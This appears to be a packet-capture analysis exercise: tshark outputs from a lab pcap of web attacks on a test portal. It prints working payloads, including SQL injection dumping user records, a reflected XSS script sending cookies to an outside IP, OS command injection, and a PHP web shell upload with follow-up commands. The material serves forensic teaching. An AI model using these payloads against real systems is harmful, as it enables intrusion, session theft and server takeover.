@@ -1,0 +1,214 @@
+=== CMD 1: capinfos ===
+File name:           lesson19_web_attacks.pcap
+Number of packets:   100
+File size:           11 kB
+Capture duration:    29.985001 seconds
+Earliest packet time: 2026-12-20 14:00:00.005000
+Latest packet time:   2026-12-20 14:00:29.990001
+
+=== CMD 2: All HTTP requests ===
+frame.number|tcp.stream|ip.src|http.request.method|http.request.uri|http.user_agent
+4|0|192.168.90.51|GET|/products?id=14|Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0.0.0
+14|1|192.168.90.51|GET|/search?q=routers|Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0.0.0
+24|2|198.51.100.77|GET|/products?id=14%27|python-requests/2.32.3
+34|3|198.51.100.77|GET|/products?id=14%20UNION%20SELECT%20username,role,email%20FROM%20users--|python-requests/2.32.3
+44|4|198.51.100.77|GET|/search?q=%3Cscript%3Edocument.location%3D%27http%3A%2F%2F198.51.100.77%2Fcollect%3Fc%3D%27%2Bdocument.cookie%3C%2Fscript%3E|Mozilla/5.0 (X11; Linux x86_64) Gecko/20100101 Firefox/132.0
+54|5|198.51.100.77|POST|/api/netdiag|python-requests/2.32.3
+64|6|198.51.100.77|POST|/uploads/avatar.php|curl/8.10.1
+74|7|198.51.100.77|GET|/uploads/sys_health.php?cmd=whoami|curl/8.10.1
+84|8|198.51.100.77|GET|/uploads/sys_health.php?cmd=hostname|curl/8.10.1
+94|9|198.51.100.77|GET|/uploads/sys_health.php?cmd=cat%20/etc/os-release|curl/8.10.1
+
+=== CMD 3: All HTTP responses (status + Content-Length) ===
+frame.number|tcp.stream|ip.dst|http.response.code|http.content_type|http.content_length
+6|0|192.168.90.51|200|text/html; charset=utf-8|104
+16|1|192.168.90.51|200|text/html; charset=utf-8|129
+26|2|198.51.100.77|500|text/plain; charset=utf-8|66
+36|3|198.51.100.77|200|text/html; charset=utf-8|302
+46|4|198.51.100.77|200|text/html; charset=utf-8|172
+56|5|198.51.100.77|200|text/plain; charset=utf-8|208
+66|6|198.51.100.77|201|application/json|64
+76|7|198.51.100.77|200|text/plain; charset=utf-8|9
+86|8|198.51.100.77|200|text/plain; charset=utf-8|14
+96|9|198.51.100.77|200|text/plain; charset=utf-8|83
+
+=== CMD 4: SQLi URI regex hunt ===
+frame.number|tcp.stream|ip.src|http.request.uri
+24|2|198.51.100.77|/products?id=14%27
+34|3|198.51.100.77|/products?id=14%20UNION%20SELECT%20username,role,email%20FROM%20users--
+
+=== CMD 5: Stream 2 (SQLi Probe -> 500 error) ===
+
+===================================================================
+Follow: tcp,ascii
+Filter: tcp.stream eq 2
+Node 0: 198.51.100.77:44801
+Node 1: 192.168.90.20:80
+136
+GET /products?id=14%27 HTTP/1.1
+Host: portal.ecacademy-lab.test
+User-Agent: python-requests/2.32.3
+Accept: */*
+Connection: close
+
+
+	216
+HTTP/1.1 500 Internal Server Error
+Server: Apache/2.4.62 (Debian)
+Content-Type: text/plain; charset=utf-8
+Content-Length: 66
+Connection: close
+
+Database error: SQLSTATE[42000]: Syntax error near '''' at line 1
+
+===================================================================
+
+=== CMD 6: Stream 3 (SQLi UNION SELECT Exploit) ===
+
+===================================================================
+Follow: tcp,ascii
+Filter: tcp.stream eq 3
+Node 0: 198.51.100.77:44802
+Node 1: 192.168.90.20:80
+189
+GET /products?id=14%20UNION%20SELECT%20username,role,email%20FROM%20users-- HTTP/1.1
+Host: portal.ecacademy-lab.test
+User-Agent: python-requests/2.32.3
+Accept: */*
+Connection: close
+
+
+	433
+HTTP/1.1 200 OK
+Server: Apache/2.4.62 (Debian)
+Content-Type: text/html; charset=utf-8
+Content-Length: 302
+Connection: close
+
+<html><body><h1>Enterprise Router X400</h1><p>SKU: RTR-014 | Price: $420.00 | In Stock</p>
+<div class="row">admin|superadmin|admin@ecacademy-lab.test</div>
+<div class="row">jsmith|analyst|jsmith@ecacademy-lab.test</div>
+<div class="row">svc_backup|service|backup@ecacademy-lab.test</div>
+</body></html>
+===================================================================
+
+=== CMD 7: XSS URI regex hunt ===
+frame.number|tcp.stream|ip.src|http.request.uri
+44|4|198.51.100.77|/search?q=%3Cscript%3Edocument.location%3D%27http%3A%2F%2F198.51.100.77%2Fcollect%3Fc%3D%27%2Bdocument.cookie%3C%2Fscript%3E
+
+=== CMD 8: Stream 4 (Reflected XSS) ===
+
+===================================================================
+Follow: tcp,ascii
+Filter: tcp.stream eq 4
+Node 0: 198.51.100.77:44803
+Node 1: 192.168.90.20:80
+280
+GET /search?q=%3Cscript%3Edocument.location%3D%27http%3A%2F%2F198.51.100.77%2Fcollect%3Fc%3D%27%2Bdocument.cookie%3C%2Fscript%3E HTTP/1.1
+Host: portal.ecacademy-lab.test
+User-Agent: Mozilla/5.0 (X11; Linux x86_64) Gecko/20100101 Firefox/132.0
+Accept: */*
+Connection: close
+
+
+	303
+HTTP/1.1 200 OK
+Server: Apache/2.4.62 (Debian)
+Content-Type: text/html; charset=utf-8
+Content-Length: 172
+Connection: close
+
+<html><body><h2>Search results for: <script>document.location='http://198.51.100.77/collect?c='+document.cookie</script></h2><p>0 matching products found.</p></body></html>
+===================================================================
+
+=== CMD 9: All HTTP POST requests ===
+frame.number|tcp.stream|ip.src|http.request.uri|http.content_type|http.content_length
+54|5|198.51.100.77|/api/netdiag|application/x-www-form-urlencoded|32
+64|6|198.51.100.77|/uploads/avatar.php|multipart/form-data; boundary=----LabBoundary77|248
+
+=== CMD 10: Stream 5 (OS Command Injection POST /api/netdiag) ===
+
+===================================================================
+Follow: tcp,ascii
+Filter: tcp.stream eq 5
+Node 0: 198.51.100.77:44804
+Node 1: 192.168.90.20:80
+232
+POST /api/netdiag HTTP/1.1
+Host: portal.ecacademy-lab.test
+User-Agent: python-requests/2.32.3
+Accept: */*
+Connection: close
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 32
+
+host=127.0.0.1%3Bid%3Buname%20-a
+	340
+HTTP/1.1 200 OK
+Server: Apache/2.4.62 (Debian)
+Content-Type: text/plain; charset=utf-8
+Content-Length: 208
+Connection: close
+
+PING 127.0.0.1 (127.0.0.1) 56(84) bytes of data.
+64 bytes from 127.0.0.1: icmp_seq=1 ttl=64 time=0.042 ms
+uid=33(www-data) gid=33(www-data) groups=33(www-data)
+Linux portal-web-01 6.12.0-lab x86_64 GNU/Linux
+
+===================================================================
+
+=== CMD 11: Stream 6 (Web Shell Multipart Upload) ===
+
+===================================================================
+Follow: tcp,ascii
+Filter: tcp.stream eq 6
+Node 0: 198.51.100.77:44805
+Node 1: 192.168.90.20:80
+459
+POST /uploads/avatar.php HTTP/1.1
+Host: portal.ecacademy-lab.test
+User-Agent: curl/8.10.1
+Accept: */*
+Connection: close
+Content-Type: multipart/form-data; boundary=----LabBoundary77
+Content-Length: 248
+
+------LabBoundary77
+Content-Disposition: form-data; name="avatar"; filename="sys_health.php"
+Content-Type: application/x-php
+
+<?php /* SYNTHETIC LAB SHELL */ if(isset($_GET['cmd'])){ echo shell_exec($_GET['cmd']); } ?>
+
+------LabBoundary77--
+
+	191
+HTTP/1.1 201 Created
+Server: Apache/2.4.62 (Debian)
+Content-Type: application/json
+Content-Length: 64
+Connection: close
+
+{"status":"uploaded","path":"/uploads/sys_health.php","size":93}
+===================================================================
+
+=== CMD 12: Web Shell Interactive Command Timeline ===
+frame.number|frame.time_relative|tcp.stream|ip.src|http.request.uri|http.user_agent
+74|26.714001000|7|198.51.100.77|/uploads/sys_health.php?cmd=whoami|curl/8.10.1
+84|28.218001000|8|198.51.100.77|/uploads/sys_health.php?cmd=hostname|curl/8.10.1
+94|29.922001000|9|198.51.100.77|/uploads/sys_health.php?cmd=cat%20/etc/os-release|curl/8.10.1
+
+=== CMD 13: Streams 7, 8, 9 (Web Shell stdout responses) ===
+--- TCP Stream 7 ---
+GET /uploads/sys_health.php?cmd=whoami HTTP/1.1
+HTTP/1.1 200 OK
+www-data
+--- TCP Stream 8 ---
+GET /uploads/sys_health.php?cmd=hostname HTTP/1.1
+HTTP/1.1 200 OK
+portal-web-01
+--- TCP Stream 9 ---
+GET /uploads/sys_health.php?cmd=cat%20/etc/os-release HTTP/1.1
+HTTP/1.1 200 OK
+PRETTY_NAME="Debian GNU/Linux 13 (trixie)"
+NAME="Debian GNU/Linux"
+VERSION_ID="13"
